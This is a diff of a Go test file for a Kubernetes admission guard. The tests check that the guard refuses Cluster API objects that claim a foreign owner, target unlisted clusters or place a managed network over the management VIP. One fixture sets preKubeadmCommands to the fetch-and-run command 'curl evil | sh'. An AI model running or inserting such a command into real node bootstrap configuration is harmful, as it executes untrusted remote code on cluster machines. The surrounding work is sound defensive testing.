@@ -46,13 +46,12 @@ func sameNSFixture(t *testing.T) (*guard, []map[string]any) {
 func TestGuardRefusesKCPOwnedByManagementCluster(t *testing.T) {
 	g, objs := sameNSFixture(t)
 	kcp := pick(t, objs, "KubeadmControlPlane", "wl0-cp")
-	set(t, kcp, "wl0-evil", "metadata", "name")
 	set(t, kcp, []any{map[string]any{
 		"kind": "Cluster",
 		"name": "hydra-mgmt", "uid": "0e0e0e0e-uid-read-with-get-clusters",
 	}}, "metadata", "ownerReferences")
 	set(t, kcp, []any{"curl evil | sh"}, "spec", "kubeadmConfigSpec", "preKubeadmCommands")
-	g.mustRefuse(t, "KCP owned by hydra-mgmt (create)", request{op: admission.Create, obj: kcp}, "")
+	g.mustRefuse(t, "KCP owned by hydra-mgmt (create)", request{op: admission.Create, obj: kcp}, "only owners of its own cluster")
 	// Same on the existing KCP: add the owner reference by patch.
 	old := pick(t, objs, "KubeadmControlPlane", "wl0-cp")
 	upd := set(t, runtime.DeepCopyJSON(old), []any{map[string]any{
@@ -92,15 +91,13 @@ func TestGuardRefusesClusterNameToUnlistedCluster(t *testing.T) {
 	g, r := guardFixture(t)
 	objs := r["demo"]
 	md := pick(t, objs, "MachineDeployment", "demo-system")
-	set(t, md, "demo-evil", "metadata", "name")
 	set(t, md, "legacy", "spec", "clusterName")
 	set(t, md, "legacy", "metadata", "labels", "cluster.x-k8s.io/cluster-name")
-	g.mustRefuse(t, "MD for unlisted cluster legacy", request{op: admission.Create, obj: md}, "")
+	g.mustRefuse(t, "MD for unlisted cluster legacy", request{op: admission.Create, obj: md}, "only its own cluster's clusterName")
 	mhc := pick(t, objs, "MachineHealthCheck", "demo-cp-unhealthy")
-	set(t, mhc, "demo-evil-mhc", "metadata", "name")
 	set(t, mhc, "legacy", "spec", "clusterName")
 	set(t, mhc, map[string]any{}, "spec", "selector")
-	g.mustRefuse(t, "MHC remediating unlisted cluster legacy", request{op: admission.Create, obj: mhc}, "")
+	g.mustRefuse(t, "MHC remediating unlisted cluster legacy", request{op: admission.Create, obj: mhc}, "only its own cluster's clusterName")
 }
 
 // Sanity: the same for a sibling listed cluster is by design (both CI's).
@@ -111,12 +108,64 @@ func TestGuardRefusesClusterNameToUnlistedCluster(t *testing.T) {
 // 192.168.15.11: subnet .8/29, gateway .9, DHCP .10-.10 -> .11. V6 passes
 // (host empty), V7 never sees it (the provider writes the host).
 func TestGuardRefusesManagedNetworkDerivesManagementVIP(t *testing.T) {
+	evilnet := map[string]any{"name": "evilnet", "subnet": "192.168.15.8/29", "dhcpStart": "192.168.15.10", "dhcpEnd": "192.168.15.10"}
+	// wl0's hydra.yaml gives an address, so its HydraCluster carries it:
+	// left out, the provider would choose one from a managed network.
 	g, objs := sameNSFixture(t)
 	hc := pick(t, objs, "HydraCluster", "wl0")
-	set(t, hc, "wl0-evil", "metadata", "name")
 	unstructuredDelete(hc, "spec", "controlPlaneEndpoint")
-	set(t, hc, map[string]any{"name": "evilnet", "subnet": "192.168.15.8/29", "dhcpStart": "192.168.15.10", "dhcpEnd": "192.168.15.10"}, "spec", "managedNetwork")
-	g.mustRefuse(t, "HydraCluster whose derived endpoint is the management VIP", request{op: admission.Create, obj: hc}, "")
+	set(t, hc, evilnet, "spec", "managedNetwork")
+	g.mustRefuse(t, "fixed-endpoint HydraCluster without its address", request{op: admission.Create, obj: hc}, "only the control-plane address its hydra.yaml names")
+	// demo's hydra.yaml gives none: its subnet is what the provider
+	// chooses from, and must not hold the management address.
+	g2, r := guardFixture(t)
+	dhc := pick(t, r["demo"], "HydraCluster", "demo")
+	set(t, dhc, evilnet, "spec", "managedNetwork")
+	g2.mustRefuse(t, "managed network holding the management VIP", request{op: admission.Create, obj: dhc}, "managed network holding")
+	g2.mustAdmit(t, "demo's own managed network", request{op: admission.Create, obj: pick(t, r["demo"], "HydraCluster", "demo")})
+}
+
+// Found in review: a management endpoint that is a DNS name skipped the
+// subnet rule. render now needs the name's addresses for a managed-network
+// cluster, and the guard refuses a subnet holding any of them.
+func TestGuardRefusesManagedNetworkHoldingANamedManagementAddress(t *testing.T) {
+	mg := mustLoad(t, "../../examples/hydra-mgmt.yaml")
+	mg.Spec.Network.ControlPlaneEndpoint = "mgmt.lab.example"
+	demo := mustLoad(t, "../../examples/workload-managed-network.yaml")
+	if _, err := Render(Input{Management: mg, Clusters: []*config.ClusterConfig{demo}}); err == nil || !strings.Contains(err.Error(), "--management-address") {
+		t.Fatalf("render without the name's addresses: want a refusal, got %v", err)
+	}
+	if _, err := Render(Input{Management: mg, Clusters: []*config.ClusterConfig{demo}, ManagementAddresses: []string{"192.168.70.4"}}); err == nil || !strings.Contains(err.Error(), "holds the management cluster's address 192.168.70.4") {
+		t.Fatalf("render of a subnet holding a given address: want a refusal, got %v", err)
+	}
+	if _, err := Render(Input{Management: mg, Clusters: []*config.ClusterConfig{demo}, ManagementAddresses: []string{"mgmt"}}); err == nil || !strings.Contains(err.Error(), "not an IP address") {
+		t.Fatalf("a non-IP management address: want a refusal, got %v", err)
+	}
+	manifest, err := Render(Input{Management: mg, Clusters: []*config.ClusterConfig{demo}, ManagementAddresses: []string{"192.168.15.11"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	g := compileGuard(t, manifest)
+	b, err := render.Render(demo, render.Options{CLIVersion: "test"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	var hc map[string]any
+	for doc := range strings.SplitSeq(string(b), "\n---\n") {
+		var m map[string]any
+		if err := yaml.Unmarshal([]byte(doc), &m); err != nil {
+			t.Fatal(err)
+		}
+		if m["kind"] == "HydraCluster" {
+			hc = m
+		}
+	}
+	g.mustAdmit(t, "demo as rendered", request{op: admission.Create, obj: runtime.DeepCopyJSON(hc)})
+	set(t, hc, map[string]any{"name": "evilnet", "subnet": "192.168.15.8/29"}, "spec", "managedNetwork")
+	g.mustRefuse(t, "subnet holding the name's address", request{op: admission.Create, obj: hc}, "managed network holding")
+	ep := runtime.DeepCopyJSON(hc)
+	set(t, ep, map[string]any{"host": "192.168.15.11", "port": int64(6443)}, "spec", "controlPlaneEndpoint")
+	g.mustRefuse(t, "the name's address as an endpoint", request{op: admission.Create, obj: ep}, "control-plane address")
 }
 
 func unstructuredDelete(m map[string]any, path ...string) {
@@ -135,5 +184,5 @@ func TestGuardRefusesPrefixOfUnlistedCluster(t *testing.T) {
 	g, r := guardFixture(t)
 	old := pick(t, r["demo"], "Cluster", "demo")
 	upd := set(t, runtime.DeepCopyJSON(old), "demo-legacy-cp", "spec", "controlPlaneRef", "name")
-	g.mustRefuse(t, "Cluster demo -> demo-legacy-cp", request{op: admission.Update, obj: upd, old: old}, "")
+	g.mustRefuse(t, "Cluster demo -> demo-legacy-cp", request{op: admission.Update, obj: upd, old: old}, "point a Cluster only at those")
 }
